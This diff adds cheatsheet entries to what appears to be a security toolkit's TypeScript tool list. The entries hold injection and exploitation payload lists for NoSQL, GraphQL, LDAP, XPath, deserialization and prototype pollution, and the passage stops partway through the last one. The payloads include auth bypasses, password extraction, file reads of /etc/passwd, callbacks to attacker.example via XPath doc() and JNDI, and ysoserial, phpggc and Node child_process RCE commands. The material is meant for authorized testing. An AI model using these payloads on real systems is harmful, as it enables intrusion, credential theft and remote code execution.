@@ -2867,4 +2867,924 @@ export const securityTools: Tool[] = [
             });
         }, { label: 'IDOR Cheatsheet' }),
     },
+
+    // =================NOSQL INJECTION=================
+    {
+        execution: 'worker',
+        manualByDefault: true,
+        id: 'nosql-injection-cheatsheet',
+        name: 'NoSQL Injection Cheatsheet',
+        description: 'NoSQL injection payloads for MongoDB, CouchDB, Redis, Cassandra and Elasticsearch (for authorized testing)',
+        category: 'security',
+        keywords: ['nosql', 'mongodb', 'couchdb', 'redis', 'cassandra', 'elasticsearch', 'injection', 'payload'],
+        informational: true,
+        recipeCompatible: false,
+        inputs: [
+            {
+                name: 'dbType',
+                type: 'select',
+                label: 'Database',
+                defaultValue: 'generic',
+                options: [
+                    { label: 'Generic / Unknown', value: 'generic' },
+                    { label: 'MongoDB', value: 'mongodb' },
+                    { label: 'CouchDB', value: 'couchdb' },
+                    { label: 'Redis', value: 'redis' },
+                    { label: 'Cassandra', value: 'cassandra' },
+                    { label: 'Elasticsearch', value: 'elasticsearch' },
+                ],
+            },
+            {
+                name: 'category',
+                type: 'select',
+                label: 'Payload Category',
+                defaultValue: 'all',
+                options: [
+                    { label: 'All Categories', value: 'all' },
+                    { label: 'Authentication Bypass', value: 'auth' },
+                    { label: 'Operator Injection', value: 'operator' },
+                    { label: 'JavaScript Injection', value: 'javascript' },
+                    { label: 'Blind / Boolean', value: 'blind' },
+                    { label: 'Enumeration', value: 'enum' },
+                ],
+            },
+        ],
+        execute: async (inputs) => wrapTool(() => {
+            const dbType = S(inputs.dbType, 'generic');
+            const category = S(inputs.category, 'all');
+
+            const payloads: Record<string, Record<string, string[]>> = {
+                auth: {
+                    generic: [
+                        `{"username":{"$ne":null},"password":{"$ne":null}}`,
+                        `{"username":{"$gt":""},"password":{"$gt":""}}`,
+                        `{"username":{"$regex":".*"},"password":{"$regex":".*"}}`,
+                        `username[$ne]=x&password[$ne]=x`,
+                        `username[$gt]=&password[$gt]=`,
+                        `username[$regex]=.*&password[$regex]=.*`,
+                        `{"$or":[{"username":"admin"},{"password":{"$ne":"x"}}]}`,
+                        `' || '1'=='1`,
+                        `' || 1==1//`,
+                        `{"username":"admin","password":{"$ne":"wrong"}}`,
+                        `{"username":{"$in":["admin","root"]},"password":{"$ne":null}}`,
+                    ],
+                    mongodb: [
+                        `{"username":{"$ne":null},"password":{"$ne":null}}`,
+                        `{"username":{"$gt":""},"password":{"$gt":""}}`,
+                        `{"username":{"$regex":"^admin"},"password":{"$ne":"x"}}`,
+                        `username[$ne]=x&password[$ne]=x`,
+                        `username[$gt]=&password[$gt]=`,
+                        `{"$or":[{"username":"admin"},{"username":{"$ne":null}}]}`,
+                        `{"username":"admin","password":{"$ne":"x"}}`,
+                    ],
+                    couchdb: [
+                        `{"$or":[{"_id":{"$gt":null}}]}`,
+                        `{"selector":{"_id":{"$gt":null}}}`,
+                        `{"selector":{"$or":[{"name":"admin"}]}}`,
+                    ],
+                    redis: [`*`, `KEYS *`, `CONFIG GET *`, `INFO`],
+                    cassandra: [`SELECT * FROM system_schema.keyspaces`, `SELECT * FROM system_auth.roles`],
+                    elasticsearch: [
+                        `{"query":{"bool":{"must":[{"match_all":{}}]}}}`,
+                        `_search?q=*`,
+                        `{"query":{"exists":{"field":"password"}}}`,
+                    ],
+                },
+                operator: {
+                    generic: [
+                        `{"$where":"return true"}`,
+                        `{"$where":"this.username == 'admin'"}`,
+                        `{"$where":"function(){return true}"}`,
+                        `{"username":{"$regex":"^a"}}`,
+                        `{"username":{"$exists":true}}`,
+                        `{"username":{"$type":"string"}}`,
+                        `{"username":{"$nin":[]}}`,
+                        `{"$nor":[{"username":"x"}]}`,
+                        `{"$expr":{"$gt":["$password",""]}}`,
+                        `{"$comment":"x"}`,
+                    ],
+                    mongodb: [
+                        `{"$where":"sleep(5000)"}`,
+                        `{"$where":"this.password.match(/^a/)"}`,
+                        `{"$expr":{"$gt":["$password",""]}}`,
+                        `{"$function":{"body":"function(){return true}","args":[],"lang":"js"}}`,
+                        `{"username":{"$regex":"^a","$options":"i"}}`,
+                        `{"$jsonSchema":{"required":["password"]}}`,
+                    ],
+                    couchdb: [
+                        `{"selector":{"$or":[{"_id":{"$gt":null}}]}}`,
+                        `{"selector":{"$not":{"_id":"x"}}}`,
+                        `{"selector":{"_id":{"$regex":"^_"}}}`,
+                    ],
+                    redis: [`EVAL "return redis.call('keys','*')" 0`, `EVAL "return redis.call('get','x')" 0`],
+                    cassandra: [`SELECT * FROM system_schema.tables`, `SELECT * FROM system_schema.columns`],
+                    elasticsearch: [`{"script":{"source":"doc['x'].value"}}`, `{"query":{"script":{"script":"true"}}}`],
+                },
+                javascript: {
+                    generic: [
+                        `'; return true; var x='`,
+                        `' || 1==1//`,
+                        `'; sleep(5000); var x='`,
+                        `'; while(true){} var x='`,
+                        `'%3Breturn%20true%3Bvar%20x='`,
+                    ],
+                    mongodb: [
+                        `'; return true; var x='`,
+                        `'; return this.username == 'admin'; var x='`,
+                        `' || 1==1//`,
+                        `'; sleep(5000); var x='`,
+                        `{"$where":"this.password.match(/^a/) && sleep(5000)"}`,
+                        `{"$where":"while(true){}"}`,
+                    ],
+                },
+                blind: {
+                    generic: [
+                        `{"username":{"$regex":"^a"}}`,
+                        `{"username":{"$regex":"^admin"}}`,
+                        `username[$regex]=^a&password[$ne]=x`,
+                        `' || substring(this.password,1,1)=='a' || '`,
+                        `' || this.password.length>0 || '`,
+                    ],
+                    mongodb: [
+                        `{"username":{"$regex":"^a"}}`,
+                        `{"$where":"this.username.match(/^a/)"}`,
+                        `{"$where":"this.password.length>0"}`,
+                        `{"$where":"this.password.match(/^a/) && sleep(5000)"}`,
+                    ],
+                    couchdb: [`{"selector":{"_id":{"$regex":"^a"}}}`, `{"selector":{"name":{"$regex":"^a"}}}`],
+                    redis: [`EXISTS key`, `STRLEN key`],
+                    cassandra: [`SELECT * FROM users WHERE username='a' ALLOW FILTERING`],
+                    elasticsearch: [`{"query":{"wildcard":{"username":"a*"}}}`],
+                },
+                enum: {
+                    generic: [
+                        `{"$where":"Object.keys(this).join(',')"}`,
+                        `{"$where":"this"}`,
+                        `{"$where":"JSON.stringify(this)"}`,
+                        `{"$where":"db.getCollectionNames()"}`,
+                    ],
+                    mongodb: [
+                        `{"$where":"db.getCollectionNames()"}`,
+                        `{"$where":"db.users.find().toArray()"}`,
+                        `{"$where":"Object.keys(this).join(',')"}`,
+                        `{"$where":"this.password"}`,
+                    ],
+                    couchdb: [`_all_docs?include_docs=true`, `_users/_all_docs`, `_config`, `_session`],
+                    redis: [`KEYS *`, `CONFIG GET *`, `INFO`, `CLIENT LIST`, `COMMAND`],
+                    cassandra: [
+                        `SELECT * FROM system_schema.keyspaces`,
+                        `SELECT * FROM system_schema.tables`,
+                        `SELECT * FROM system_auth.roles`,
+                        `SELECT * FROM system_auth.role_members`,
+                    ],
+                    elasticsearch: [`_cat/indices`, `_nodes`, `_cluster/health`, `_search?q=*`],
+                },
+            };
+
+            const dbLabels: Record<string, string> = {
+                generic: 'Generic / Unknown',
+                mongodb: 'MongoDB',
+                couchdb: 'CouchDB',
+                redis: 'Redis',
+                cassandra: 'Cassandra',
+                elasticsearch: 'Elasticsearch',
+            };
+            const categoryLabels: Record<string, string> = {
+                auth: 'Authentication Bypass',
+                operator: 'Operator Injection',
+                javascript: 'JavaScript Injection',
+                blind: 'Blind / Boolean',
+                enum: 'Enumeration',
+            };
+
+            const sections: CheatsheetSection[] = [];
+            const categories = category === 'all' ? Object.keys(payloads) : [category];
+            for (const cat of categories) {
+                const group = payloads[cat];
+                if (!group) continue;
+                const generic = group.generic ?? [];
+                const specific = dbType !== 'generic' ? (group[dbType] ?? []) : [];
+                if (generic.length > 0) {
+                    sections.push({ title: `${categoryLabels[cat] ?? cat} — Generic`, items: generic });
+                }
+                if (specific.length > 0) {
+                    sections.push({ title: `${categoryLabels[cat] ?? cat} — ${dbLabels[dbType] ?? dbType}`, items: specific });
+                }
+            }
+
+            return cheatsheetResult('NoSQL Injection Cheatsheet', sections, {
+                context: [
+                    { label: 'Database', value: dbLabels[dbType] ?? dbType },
+                    { label: 'Category', value: category === 'all' ? 'All Categories' : (categoryLabels[category] ?? category) },
+                ],
+            });
+        }, { label: 'NoSQL Injection' }),
+    },
+
+    // =================GRAPHQL SECURITY=================
+    {
+        execution: 'worker',
+        manualByDefault: true,
+        id: 'graphql-security-cheatsheet',
+        name: 'GraphQL Security Cheatsheet',
+        description: 'GraphQL introspection, enumeration, authorization, injection, batching and CSRF payloads (for authorized testing)',
+        category: 'security',
+        keywords: ['graphql', 'api', 'introspection', 'batching', 'idor', 'injection', 'payload'],
+        informational: true,
+        recipeCompatible: false,
+        inputs: [
+            {
+                name: 'category',
+                type: 'select',
+                label: 'Category',
+                defaultValue: 'all',
+                options: [
+                    { label: 'All Categories', value: 'all' },
+                    { label: 'Introspection', value: 'introspection' },
+                    { label: 'Schema Enumeration', value: 'enumeration' },
+                    { label: 'Authorization / IDOR', value: 'auth' },
+                    { label: 'Injection', value: 'injection' },
+                    { label: 'Batching / DoS', value: 'batching' },
+                    { label: 'CSRF / Transport', value: 'csrf' },
+                ],
+            },
+        ],
+        execute: async (inputs) => wrapTool(() => {
+            const category = S(inputs.category, 'all');
+
+            const sections: Record<string, CheatsheetSection> = {
+                introspection: {
+                    title: 'Introspection',
+                    items: [
+                        `{__schema{types{name kind}}}`,
+                        `{__schema{queryType{name} mutationType{name} subscriptionType{name}}}`,
+                        `{__type(name:"User"){name fields{name type{name kind ofType{name}}}}}`,
+                        `query IntrospectionQuery{__schema{queryType{name} mutationType{name} types{...FullType}}} fragment FullType on __Type{kind name fields(includeDeprecated:true){name args{name type{name kind ofType{name}}} type{name kind ofType{name}}} inputFields{name type{name kind}} interfaces{name} enumValues{name} possibleTypes{name}}`,
+                        `{__schema{directives{name locations args{name}}}}`,
+                        `{__typename}`,
+                        `{__schema{types{name fields{name}}}}`,
+                        `{__schema{mutationType{name}}}`,
+                    ],
+                },
+                enumeration: {
+                    title: 'Schema Enumeration',
+                    items: [
+                        `{__schema{types{name kind fields{name args{name type{name}}}}}}`,
+                        `query{__type(name:"Query"){fields{name args{name}}}}`,
+                        `query{__type(name:"Mutation"){fields{name}}}`,
+                        `query{user(id:1){id email role}}`,
+                        `query{users{id email role}}`,
+                        `query{viewer{id email}}`,
+                        `{__schema{types{name kind description}}}`,
+                        `query{usr{id}}`,
+                        `query{__type(name:"SecretType"){name fields{name}}}`,
+                    ],
+                },
+                auth: {
+                    title: 'Authorization / IDOR',
+                    items: [
+                        `{a:user(id:1){email} b:user(id:2){email}}`,
+                        `mutation{updateUser(id:2,role:"admin"){id role}}`,
+                        `mutation{deleteUser(id:2){id}}`,
+                        `mutation{updateUser(input:{id:2,role:"admin"}){id role}}`,
+                        `query{node(id:"..."){... on User{email role}}}`,
+                        `query{user(id:2){... on Admin{secret}}}`,
+                        `mutation{createUser(input:{email:"x",role:"admin"}){id}}`,
+                        `query{users(first:1000){id email role}}`,
+                        `mutation{updateUser(id:2,isAdmin:true){id isAdmin}}`,
+                    ],
+                },
+                injection: {
+                    title: 'Injection',
+                    items: [
+                        `query{user(id:"1 OR 1=1"){id}}`,
+                        `query{user(id:"1'"){id}}`,
+                        `query{search(q:"' OR 1=1--"){id}}`,
+                        `query{user(id:"1\\"){id}}`,
+                        `query{user(id:"{\\"$ne\\":null}"){id}}`,
+                        `query{user(id:"1; WAITFOR DELAY '0:0:5'"){id}}`,
+                        `query{user(id:"1 UNION SELECT password FROM users"){id}}`,
+                        'query{user(id:"${7*7}"){id}}',
+                        `query{search(q:"<script>alert(1)</script>"){id}}`,
+                        `{"query":"query($id:ID!){user(id:$id){id}}","variables":{"id":"1 OR 1=1"}}`,
+                    ],
+                },
+                batching: {
+                    title: 'Batching / DoS',
+                    items: [
+                        `[{"query":"{__typename}"},{"query":"{__typename}"}]`,
+                        `[{"query":"mutation{login(user:\\"a\\",pass:\\"1\\"){token}}"},{"query":"mutation{login(user:\\"a\\",pass:\\"2\\"){token}}"}]`,
+                        `{a:__typename b:__typename c:__typename d:__typename e:__typename}`,
+                        `query{user(id:1){friends{friends{friends{friends{id}}}}}}`,
+                        `fragment F on User{...F} query{user{...F}}`,
+                        `query{__schema{types{fields{type{ofType{ofType{ofType{name}}}}}}}}`,
+                        `query{search(q:"*"){id}}`,
+                        `query{users(first:999999){id}}`,
+                    ],
+                },
+                csrf: {
+                    title: 'CSRF / Transport',
+                    items: [
+                        `GET /graphql?query={__typename}`,
+                        `POST /graphql Content-Type: application/x-www-form-urlencoded — query={__typename}`,
+                        `POST /graphql Content-Type: application/graphql — raw query body`,
+                        `POST /graphql Content-Type: text/plain (simple request, no preflight)`,
+                        `form action="/graphql" method="POST" with query=mutation{...}`,
+                        `GET /graphql?query=mutation{updateUser(id:2,role:"admin"){id}}`,
+                        `Missing CSRF token / Origin not validated`,
+                        `WebSocket subscription without origin check`,
+                        `CORS Access-Control-Allow-Origin: * with credentials`,
+                    ],
+                },
+            };
+
+            const categoryLabels: Record<string, string> = {
+                all: 'All Categories',
+                introspection: 'Introspection',
+                enumeration: 'Schema Enumeration',
+                auth: 'Authorization / IDOR',
+                injection: 'Injection',
+                batching: 'Batching / DoS',
+                csrf: 'CSRF / Transport',
+            };
+
+            const selected: CheatsheetSection[] = category === 'all'
+                ? Object.values(sections)
+                : [sections[category]].filter((section): section is CheatsheetSection => Boolean(section));
+
+            return cheatsheetResult('GraphQL Security Cheatsheet', selected, {
+                context: [{ label: 'Category', value: categoryLabels[category] ?? category }],
+            });
+        }, { label: 'GraphQL Security' }),
+    },
+
+    // =================LDAP INJECTION=================
+    {
+        execution: 'worker',
+        manualByDefault: true,
+        id: 'ldap-injection-cheatsheet',
+        name: 'LDAP Injection Cheatsheet',
+        description: 'LDAP and Active Directory injection payloads (for authorized testing)',
+        category: 'security',
+        keywords: ['ldap', 'active', 'directory', 'injection', 'ad', 'filter', 'payload'],
+        informational: true,
+        recipeCompatible: false,
+        inputs: [
+            {
+                name: 'category',
+                type: 'select',
+                label: 'Category',
+                defaultValue: 'all',
+                options: [
+                    { label: 'All Categories', value: 'all' },
+                    { label: 'Authentication Bypass', value: 'auth' },
+                    { label: 'Filter Injection', value: 'filter' },
+                    { label: 'Blind / Boolean', value: 'blind' },
+                    { label: 'Active Directory', value: 'ad' },
+                    { label: 'Encoding', value: 'encoding' },
+                ],
+            },
+        ],
+        execute: async (inputs) => wrapTool(() => {
+            const category = S(inputs.category, 'all');
+
+            const sections: Record<string, CheatsheetSection> = {
+                auth: {
+                    title: 'Authentication Bypass',
+                    items: [
+                        `*`,
+                        `*)(uid=*))(|(uid=*`,
+                        `admin*`,
+                        `*)(cn=*`,
+                        `*)(objectClass=*`,
+                        `*)(|(password=*))`,
+                        `*))%00`,
+                        `*)(uid=*)(userPassword=*`,
+                        `admin)(&(password=*))`,
+                        `)(|(uid=*`,
+                        `*)(sAMAccountName=*`,
+                    ],
+                },
+                filter: {
+                    title: 'Filter Injection',
+                    items: [
+                        `*)(cn=*`,
+                        `admin)(&(password=*))`,
+                        `*)(|(cn=*)(sn=*))`,
+                        `*)(mail=*@*`,
+                        `*)(objectClass=*`,
+                        `*)(&(objectClass=user)(cn=*`,
+                        `)(|(userPassword=*))`,
+                        `*)(description=*`,
+                        `*)(memberOf=*`,
+                        `*)(userPrincipalName=*`,
+                    ],
+                },
+                blind: {
+                    title: 'Blind / Boolean',
+                    items: [
+                        `*)(cn=a*`,
+                        `*)(cn=b*`,
+                        `*)(cn=admin)(|(password=a*`,
+                        `admin)(&(password=a*))`,
+                        `*)(&(objectClass=user)(sAMAccountName=a*`,
+                        `*)(&(userPassword=a*`,
+                        `*)(&(cn=admin)(userPassword=a*`,
+                    ],
+                },
+                ad: {
+                    title: 'Active Directory',
+                    items: [
+                        `(&(objectCategory=person)(objectClass=user))`,
+                        `(&(objectCategory=person)(objectClass=user)(adminCount=1))`,
+                        `(userAccountControl:1.2.840.113556.1.4.803:=512)`,
+                        `(userAccountControl:1.2.840.113556.1.4.803:=2)`,
+                        `(ms-Mcs-AdmPwd=*)`,
+                        `(servicePrincipalName=*)`,
+                        `(memberOf=CN=Domain Admins,CN=Users,DC=corp,DC=local)`,
+                        `(&(objectClass=user)(!(userAccountControl:1.2.840.113556.1.4.803:=2)))`,
+                        `(msDS-AllowedToDelegateTo=*)`,
+                        `(userPassword=*)`,
+                    ],
+                },
+                encoding: {
+                    title: 'Encoding',
+                    items: [
+                        `\\2a  (*)`,
+                        `\\28  (()`,
+                        `\\29  ())`,
+                        `\\5c  (\\)`,
+                        `\\00  (NUL)`,
+                        `%2a`,
+                        `%28`,
+                        `%29`,
+                        `%00`,
+                        `*))%00`,
+                        `\\2a\\29\\28`,
+                    ],
+                },
+            };
+
+            const categoryLabels: Record<string, string> = {
+                all: 'All Categories',
+                auth: 'Authentication Bypass',
+                filter: 'Filter Injection',
+                blind: 'Blind / Boolean',
+                ad: 'Active Directory',
+                encoding: 'Encoding',
+            };
+
+            const selected: CheatsheetSection[] = category === 'all'
+                ? Object.values(sections)
+                : [sections[category]].filter((section): section is CheatsheetSection => Boolean(section));
+
+            return cheatsheetResult('LDAP Injection Cheatsheet', selected, {
+                context: [{ label: 'Category', value: categoryLabels[category] ?? category }],
+            });
+        }, { label: 'LDAP Injection' }),
+    },
+
+    // =================XPATH INJECTION=================
+    {
+        execution: 'worker',
+        manualByDefault: true,
+        id: 'xpath-injection-cheatsheet',
+        name: 'XPath Injection Cheatsheet',
+        description: 'XPath injection payloads for authentication bypass, extraction and blind testing (for authorized testing)',
+        category: 'security',
+        keywords: ['xpath', 'xml', 'injection', 'xquery', 'payload', 'blind'],
+        informational: true,
+        recipeCompatible: false,
+        inputs: [
+            {
+                name: 'category',
+                type: 'select',
+                label: 'Category',
+                defaultValue: 'all',
+                options: [
+                    { label: 'All Categories', value: 'all' },
+                    { label: 'Authentication Bypass', value: 'auth' },
+                    { label: 'Boolean', value: 'boolean' },
+                    { label: 'Data Extraction', value: 'extraction' },
+                    { label: 'Blind', value: 'blind' },
+                    { label: 'Advanced / XPath 2.0', value: 'advanced' },
+                ],
+            },
+        ],
+        execute: async (inputs) => wrapTool(() => {
+            const category = S(inputs.category, 'all');
+
+            const sections: Record<string, CheatsheetSection> = {
+                auth: {
+                    title: 'Authentication Bypass',
+                    items: [
+                        `' or '1'='1`,
+                        `' or 1=1 or ''='`,
+                        `x' or '1'='1`,
+                        `' or true() or '`,
+                        `admin' or '1'='1`,
+                        `' or name()='username' or '`,
+                        `' or 1=1 or '`,
+                        `') or ('1'='1`,
+                        `' or ''='`,
+                        `" or "1"="1`,
+                    ],
+                },
+                boolean: {
+                    title: 'Boolean',
+                    items: [
+                        `' or string-length(name(/*))>0 or '`,
+                        `' or count(/*)>0 or '`,
+                        `' or substring(name(/*[1]),1,1)='r' or '`,
+                        `' or contains(name(/*),'user') or '`,
+                        `' or 1=1 and '1'='1`,
+                        `' or name(/*[1])='users' or '`,
+                        `' or count(//user)>0 or '`,
+                        `' or string-length(//user[1]/password)>5 or '`,
+                    ],
+                },
+                extraction: {
+                    title: 'Data Extraction',
+                    items: [
+                        `' or name(/*[1]) or '`,
+                        `' or name(/*[1]/*[1]) or '`,
+                        `' or //user[1]/username/text() or '`,
+                        `' or //user[1]/password/text() or '`,
+                        `' or count(//user) or '`,
+                        `' or string(//user[1]/@id) or '`,
+                        `' or substring(//user[1]/password,1,1) or '`,
+                        `' or normalize-space(//user[1]/username) or '`,
+                        `' or //user[1]/password or '`,
+                    ],
+                },
+                blind: {
+                    title: 'Blind',
+                    items: [
+                        `' or substring(//user[1]/password,1,1)='a' or '`,
+                        `' or string-length(//user[1]/password)>5 or '`,
+                        `' or contains(//user[1]/password,'a') or '`,
+                        `' or //user[1]/password[starts-with(.,'a')] or '`,
+                        `' or count(//user[position()=1])>0 or '`,
+                        `' or name(/*[1])='users' or '`,
+                    ],
+                },
+                advanced: {
+                    title: 'Advanced / XPath 2.0',
+                    items: [
+                        `' or doc('http://attacker.example/') or '`,
+                        `' or doc('file:///etc/passwd') or '`,
+                        `' or unparsed-text('file:///etc/passwd') or '`,
+                        `' or system-property('xsl:vendor') or '`,
+                        `' or function-lookup(QName('http://www.w3.org/2005/xpath-functions','doc'),1)('http://attacker.example/') or '`,
+                        `' or resolve-uri('x') or '`,
+                        `' or base-uri(/*) or '`,
+                        `' or document-uri(/*) or '`,
+                    ],
+                },
+            };
+
+            const categoryLabels: Record<string, string> = {
+                all: 'All Categories',
+                auth: 'Authentication Bypass',
+                boolean: 'Boolean',
+                extraction: 'Data Extraction',
+                blind: 'Blind',
+                advanced: 'Advanced / XPath 2.0',
+            };
+
+            const selected: CheatsheetSection[] = category === 'all'
+                ? Object.values(sections)
+                : [sections[category]].filter((section): section is CheatsheetSection => Boolean(section));
+
+            return cheatsheetResult('XPath Injection Cheatsheet', selected, {
+                context: [{ label: 'Category', value: categoryLabels[category] ?? category }],
+            });
+        }, { label: 'XPath Injection' }),
+    },
+
+    // =================DESERIALIZATION=================
+    {
+        execution: 'worker',
+        manualByDefault: true,
+        id: 'deserialization-cheatsheet',
+        name: 'Deserialization Cheatsheet',
+        description: 'Insecure deserialization detection and exploitation payloads across Java, PHP, Python, .NET, Node and Ruby (for authorized testing)',
+        category: 'security',
+        keywords: ['deserialization', 'serialization', 'pickle', 'ysoserial', 'phpggc', 'viewstate', 'gadget', 'payload'],
+        informational: true,
+        recipeCompatible: false,
+        inputs: [
+            {
+                name: 'platform',
+                type: 'select',
+                label: 'Platform',
+                defaultValue: 'all',
+                options: [
+                    { label: 'All Platforms', value: 'all' },
+                    { label: 'Java', value: 'java' },
+                    { label: 'PHP', value: 'php' },
+                    { label: 'Python', value: 'python' },
+                    { label: '.NET', value: 'dotnet' },
+                    { label: 'Node.js', value: 'node' },
+                    { label: 'Ruby', value: 'ruby' },
+                ],
+            },
+            {
+                name: 'category',
+                type: 'select',
+                label: 'Category',
+                defaultValue: 'all',
+                options: [
+                    { label: 'All Categories', value: 'all' },
+                    { label: 'Detection', value: 'detection' },
+                    { label: 'Exploitation Payloads', value: 'exploitation' },
+                    { label: 'Tools', value: 'tools' },
+                ],
+            },
+        ],
+        execute: async (inputs) => wrapTool(() => {
+            const platform = S(inputs.platform, 'all');
+            const category = S(inputs.category, 'all');
+
+            const platformLabels: Record<string, string> = {
+                java: 'Java',
+                php: 'PHP',
+                python: 'Python',
+                dotnet: '.NET',
+                node: 'Node.js',
+                ruby: 'Ruby',
+            };
+
+            const payloads: Record<string, string[]> = {
+                java: [
+                    `ysoserial CommonsCollections1 'id'`,
+                    `ysoserial CommonsCollections5 'id'`,
+                    `ysoserial CommonsCollections6 'id'`,
+                    `ysoserial CommonsBeanutils1 'id'`,
+                    `ysoserial Spring1 'id'`,
+                    `ysoserial Groovy1 'id'`,
+                    `ysoserial URLDNS 'http://attacker.example/'`,
+                    `ysoserial JRMPClient 'attacker.example:1099'`,
+                    `java -jar ysoserial.jar CommonsCollections1 'id' | base64 -w0`,
+                    '${jndi:ldap://attacker.example/a}',
+                    '${jndi:rmi://attacker.example/a}',
+                    '${jndi:dns://attacker.example/a}',
+                    `rmi://attacker.example:1099/Exploit`,
+                    `ldap://attacker.example:1389/Exploit`,
+                ],
+                php: [
+                    `O:4:"User":1:{s:4:"name";s:5:"admin";}`,
+                    `a:2:{i:0;s:3:"foo";i:1;s:3:"bar";}`,
+                    `O:8:"stdClass":1:{s:3:"cmd";s:2:"id";}`,
+                    `__wakeup() / __destruct() / __toString() / __call() / __invoke() / __get() / __set()`,
+                    `phar:///tmp/archive.phar/file.txt`,
+                    `phpggc Laravel/RCE1 system id`,
+                    `phpggc Monolog/RCE1 system id`,
+                    `phpggc Symfony/RCE4 system id`,
+                    `phpggc Guzzle/FW1 /var/www/html/shell.php /tmp/shell.php`,
+                    `session.serialize_handler=php with a crafted session file`,
+                    `unserialize(base64_decode('...'))`,
+                ],
+                python: [
+                    `pickle.loads(b"...")`,
+                    `cos\\nsystem\\n(S'id'\\ntR.`,
+                    `(dp0\\nS'id'\\np1\\nios\\nsystem\\np2\\nRp3\\n.`,
+                    `!!python/object/apply:os.system ["id"]`,
+                    `!!python/object/apply:subprocess.check_output [["id"]]`,
+                    `class Exploit: def __reduce__(self): return (os.system, ("id",))`,
+                    `yaml.load(payload, Loader=yaml.Loader)`,
+                    `jsonpickle.decode(...)`,
+                    `dill.loads(...)`,
+                    `joblib.load(...)`,
+                    `torch.load(...)`,
+                ],
+                dotnet: [
+                    `AAEAAAD/////AQAAAAAAAAAMAgAAAE...`,
+                    `ysoserial.exe -g TypeConfuseDelegate -f BinaryFormatter -o base64 -c "calc"`,
+                    `ysoserial.exe -g TextFormattingRunProperties -f LosFormatter -o base64 -c "calc"`,
+                    `ysoserial.exe -g WindowsIdentity -f BinaryFormatter -o base64 -c "calc"`,
+                    `ObjectStateFormatter / LosFormatter / BinaryFormatter / NetDataContractSerializer / SoapFormatter`,
+                    `__VIEWSTATE / __VIEWSTATEGENERATOR / __EVENTVALIDATION`,
+                    `machineKey decryption → ViewState RCE`,
+                    `TypeConfuseDelegate`,
+                    `ActivitySurrogateDisableTypeCheck`,
+                    `DataSet gadget`,
+                ],
+                node: [
+                    `{"rce":"_$$ND_FUNC$$_function(){require('child_process').exec('id')}()"}`,
+                    `{"rce":"_$$ND_FUNC$$_function(){return process.mainModule.require('child_process').execSync('id').toString()}()"}`,
+                    `node-serialize unserialize()`,
+                    `funcster / serialize-javascript eval`,
+                    `{"__proto__":{"polluted":true}}`,
+                    `{"constructor":{"prototype":{"polluted":true}}}`,
+                    `vm.runInNewContext with untrusted input`,
+                    `eval / new Function`,
+                    `require('child_process').execSync('id')`,
+                ],
+                ruby: [
+                    `Marshal.load(payload)`,
+                    `YAML.load(payload) / Psych.load`,
+                    `--- !ruby/object:Gem::Requirement\\nrequirements:\\n  !ruby/object:Gem::Version\\n    version: "..."`,
+                    `Gem::Requirement / Gem::Installer gadget`,
+                    `Universal Deserialisation Gadget for Ruby 2.x-3.x`,
+                    `Marshal.dump / Marshal.load`,
+                    `JSON.load with create_additions: true`,
+                    `Oj.load with mode: :object`,
+                    `Rails ActiveSupport::MessageVerifier / MessageEncryptor with a known secret`,
+                    `YAML.unsafe_load`,
+                ],
+            };
+
+            const detection: CheatsheetSection = {
+                title: 'Detection',
+                items: [
+                    'Java: hex aced0005 or base64 rO0AB',
+                    'Java: gzip-compressed stream starts with 1f8b',
+                    'PHP: O:4:"User":... or a:2:{...}',
+                    'Python: pickle protocol 4 starts with bytes 80 04',
+                    '.NET: base64 AAEAAAD///// (BinaryFormatter)',
+                    '.NET ViewState: /wEPDw...',
+                    'Node: _$$ND_FUNC$$_',
+                    'Ruby: Marshal starts with bytes 04 08',
+                    'YAML: !ruby/object: or !!python/object/apply:',
+                    'Check cookies, hidden fields, ViewState, session stores, cache entries and message queues',
+                ],
+            };
+
+            const tools: CheatsheetSection = {
+                title: 'Tools',
+                items: [
+                    'ysoserial (Java)',
+                    'ysoserial.net (.NET)',
+                    'PHPGGC (PHP)',
+                    'marshalsec (Java JNDI)',
+                    'JNDIExploit / JNDI-Injection-Exploit',
+                    'pickleassem (Python)',
+                    'Freddy (Java deserialization)',
+                    'GadgetProbe (Java)',
+                    'SerializationDumper (Java)',
+                    'Burp extensions: Java Deserialization Scanner, GadgetProbe',
+                ],
+            };
+
+            const sections: CheatsheetSection[] = [];
+            if (category === 'all' || category === 'detection') sections.push(detection);
+            if (category === 'all' || category === 'exploitation') {
+                const platforms = platform === 'all' ? Object.keys(payloads) : [platform];
+                for (const key of platforms) {
+                    const items = payloads[key];
+                    if (items && items.length > 0) {
+                        sections.push({ title: platformLabels[key] ?? key, items });
+                    }
+                }
+            }
+            if (category === 'all' || category === 'tools') sections.push(tools);
+
+            return cheatsheetResult('Deserialization Cheatsheet', sections, {
+                context: [
+                    { label: 'Platform', value: platform === 'all' ? 'All Platforms' : (platformLabels[platform] ?? platform) },
+                    { label: 'Category', value: category === 'all' ? 'All Categories' : category },
+                ],
+            });
+        }, { label: 'Deserialization' }),
+    },
+
+    // =================PROTOTYPE POLLUTION=================
+    {
+        execution: 'worker',
+        manualByDefault: true,
+        id: 'prototype-pollution-cheatsheet',
+        name: 'Prototype Pollution Cheatsheet',
+        description: 'Client-side and server-side prototype pollution payloads, sinks and gadget chains (for authorized testing)',
+        category: 'security',
+        keywords: ['prototype', 'pollution', 'javascript', 'node', 'proto', 'constructor', 'gadget', 'payload'],
+        informational: true,
+        recipeCompatible: false,
+        inputs: [
+            {
+                name: 'category',
+                type: 'select',
+                label: 'Category',
+                defaultValue: 'all',
+                options: [
+                    { label: 'All Categories', value: 'all' },
+                    { label: 'Payloads', value: 'payloads' },
+                    { label: 'Filter Bypass', value: 'bypass' },
+                    { label: 'Sinks', value: 'sinks' },
+                    { label: 'Detection', value: 'detection' },
+                    { label: 'Gadget Chains', value: 'gadgets' },
+                ],
+            },
+        ],
+        execute: async (inputs) => wrapTool(() => {
+            const category = S(inputs.category, 'all');
+
+            const sections: Record<string, CheatsheetSection> = {
+                payloads: {
+                    title: 'Payloads',
+                    items: [
+                        `__proto__[isAdmin]=true`,
+                        `__proto__.isAdmin=true`,
+                        `constructor[prototype][isAdmin]=true`,
+                        `constructor.prototype.isAdmin=true`,
+                        `{"__proto__":{"isAdmin":true}}`,
+                        `{"constructor":{"prototype":{"isAdmin":true}}}`,
+                        `{"__proto__":{"polluted":"yes"}}`,
+                        `{"__proto__":{"toString":"..."}}`,
+                        `{"__proto__":{"isAdmin":true},"__proto__":{"role":"admin"}}`,
+                        `?__proto__[isAdmin]=true`,
+                        `?constructor[prototype][isAdmin]=true`,
